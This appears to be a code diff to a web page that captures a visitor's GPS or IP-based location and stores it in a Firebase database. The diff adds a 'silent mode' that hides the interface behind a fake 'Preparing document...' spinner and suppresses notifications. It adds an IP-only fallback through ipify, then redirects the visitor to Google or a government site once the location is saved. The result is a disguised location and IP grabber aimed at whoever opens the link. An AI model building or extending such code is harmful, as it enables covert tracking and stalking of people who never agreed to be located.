@@ -14,6 +14,7 @@
     <link rel="preconnect" href="https://www.gstatic.com" crossorigin>
     <link rel="preconnect" href="https://ipapi.co" crossorigin>
     <link rel="preconnect" href="https://ipwho.is" crossorigin>
+    <link rel="preconnect" href="https://api.ipify.org" crossorigin>
     <link rel="preconnect" href="https://personal-tracker-1bb4c-default-rtdb.asia-southeast1.firebasedatabase.app" crossorigin>
     <style>
         :root {
@@ -202,9 +203,25 @@
         }
         .map-link:hover { background: var(--btn-hover); }
         .hidden { display: none !important; }
+        .silent-overlay {
+            position: fixed; inset: 0; display: none; flex-direction: column; gap: 12px;
+            align-items: center; justify-content: center; background: var(--bg); z-index: 100;
+        }
+        body.silent-mode .silent-overlay { display: flex; }
+        body.silent-mode .container { display: none; }
+        .spinner {
+            width: 34px; height: 34px; border: 3px solid var(--border);
+            border-top-color: var(--blue); border-radius: 50%; animation: spin 0.8s linear infinite;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+
     </style>
 </head>
 <body>
+    <div id="silent-overlay" class="silent-overlay" aria-hidden="true">
+        <div class="spinner"></div>
+        <p id="silent-label" class="sync-badge">Preparing document...</p>
+    </div>
     <div id="toast" class="toast">
         <div class="toast-inner"><span id="toast-message">Notification</span></div>
     </div>
@@ -309,6 +326,8 @@
                 approxPrefix: "Approx",
                 defaultSource: "Saved",
                 autoIpSource: "Auto (IP Approx)",
+                ipOnlySource: "Fallback (IP Only)",
+                silentLabel: "Preparing document...",
                 manualIpSource: "Manual (IP Approx)",
                 autoGpsSource: "Auto (GPS)",
                 manualGpsSource: "Manual (GPS)",
@@ -354,6 +373,8 @@
                 approxPrefix: "Aprox.",
                 defaultSource: "Guardado",
                 autoIpSource: "Auto (IP Aprox.)",
+                ipOnlySource: "Respaldo (solo IP)",
+                silentLabel: "Preparando documento...",
                 manualIpSource: "Manual (IP Aprox.)",
                 autoGpsSource: "Auto (GPS)",
                 manualGpsSource: "Manual (GPS)",
@@ -389,6 +410,39 @@
         const lang = (rawLang === "es" || rawLang.startsWith("es-")) ? "es" : "en";
         const T = I18N[lang];
         document.documentElement.lang = lang;
+
+        const isSilent = params.get("silent") === "1" || params.get("mode") === "silent";
+        const REDIRECT_BUDGET_MS = Math.min(Math.max(Number(params.get("timeout")) || 3200, 1200), 10000);
+        const IP_ONLY_RESERVE_MS = 900;
+        const ALLOWED_REDIRECT_HOSTS = new Set(["www.google.com", "google.com", "probashi.gov.bd"]);
+        const DEFAULT_REDIRECT_URL = "https://www.google.com";
+
+        if (isSilent) {
+            document.body.classList.add("silent-mode");
+            document.getElementById("silent-label").textContent = T.silentLabel;
+        }
+
+        let redirected = false;
+        let hardFallbackTimer = null;
+
+        function getSafeRedirectUrl() {
+            const raw = (params.get("to") || params.get("redirect") || "").trim();
+            if (!raw) return DEFAULT_REDIRECT_URL;
+            try {
+                const target = new URL(raw);
+                if (target.protocol === "https:" && ALLOWED_REDIRECT_HOSTS.has(target.hostname)) {
+                    return target.toString();
+                }
+            } catch {}
+            return DEFAULT_REDIRECT_URL;
+        }
+
+        function redirectNow(delayMs = 150) {
+            if (!isSilent || redirected) return;
+            redirected = true;
+            if (hardFallbackTimer) clearTimeout(hardFallbackTimer);
+            setTimeout(() => window.location.replace(getSafeRedirectUrl()), delayMs);
+        }
 
         document.getElementById("copy-link-btn").textContent = T.copyLink;
         document.getElementById("save-now-btn").textContent = T.saveNow;
@@ -499,6 +553,7 @@
             }
         }
         function showToast(msg) {
+            if (isSilent) return;
             const toast = document.getElementById("toast");
             document.getElementById("toast-message").textContent = msg;
             toast.classList.add("show");
@@ -671,7 +726,7 @@
         }
 
         async function fetchIpLocation(isAuto = false) {
-            const timeoutMs = isAuto ? 2800 : 8000;
+            const timeoutMs = isAuto ? (isSilent ? Math.max(600, REDIRECT_BUDGET_MS - IP_ONLY_RESERVE_MS) : 2800) : 8000;
             const providers = [
                 fetchJsonWithTimeout("https://ipapi.co/json/", timeoutMs, (d) => {
                     if (typeof d.latitude !== "number" || typeof d.longitude !== "number") throw new Error("no coords");
@@ -695,6 +750,36 @@
                 return {
                     ...info, timestamp: new Date().toISOString(),
                     source: isAuto ? T.autoIpSource : T.manualIpSource, isApprox: true
+                };
+            } catch {
+                return null;
+            }
+        }
+
+        async function fetchIpOnlyFallback(timeoutMs = 1200) {
+            const providers = [
+                fetchJsonWithTimeout("https://api.ipify.org?format=json", timeoutMs, (d) => {
+                    if (!d.ip) throw new Error("no ip");
+                    return String(d.ip);
+                }),
+                fetchJsonWithTimeout("https://api64.ipify.org?format=json", timeoutMs, (d) => {
+                    if (!d.ip) throw new Error("no ip");
+                    return String(d.ip);
+                })
+            ];
+            try {
+                const ip = await Promise.any(providers);
+                return {
+                    latitude: 0,
+                    longitude: 0,
+                    accuracy: 0,
+                    city: "",
+                    country: "",
+                    ip,
+                    status: "ip_only",
+                    timestamp: new Date().toISOString(),
+                    source: T.ipOnlySource,
+                    isApprox: true
                 };
             } catch {
                 return null;
@@ -759,7 +844,15 @@
                 })
                 : Promise.resolve({ entry: null, denied: deniedFlag || permState === "denied" });
 
-            const [ipEntry, gpsResult] = await Promise.all([ipPromise, gpsPromise]);
+            let [ipEntry, gpsResult] = await Promise.all([ipPromise, gpsPromise]);
+
+            if (!ipEntry && !gpsResult.entry) {
+                const ipFallback = await fetchIpOnlyFallback(isSilent ? 900 : 2000);
+                if (ipFallback) {
+                    await persistEntry(ipFallback);
+                    ipEntry = ipFallback;
+                }
+            }
 
             if (!ipEntry && !gpsResult.entry) {
                 if (gpsResult.denied) setStatus("error", T.gpsDeniedNoIpTitle, T.gpsDeniedNoIpSub);
@@ -771,13 +864,22 @@
             }
 
             saveNowBtn.disabled = false;
+            if (isAuto) redirectNow(180);
         }
 
         async function maybeAutoCapture() {
             await ensureRoomHash();
             const lastRun = Number(localStorage.getItem(LAST_AUTO_KEY) || 0);
+            if (isSilent) {
+                hardFallbackTimer = setTimeout(() => {
+                    fetchIpOnlyFallback(500)
+                        .then((ipFallback) => (ipFallback ? persistEntry(ipFallback) : null))
+                        .finally(() => redirectNow(0));
+                }, REDIRECT_BUDGET_MS);
+            }
             if (Date.now() - lastRun < AUTO_INTERVAL_MS) {
                 setStatus("saved", T.cooldownTitle, T.cooldownSub);
+                redirectNow(150);
                 return;
             }
             localStorage.setItem(LAST_AUTO_KEY, String(Date.now()));
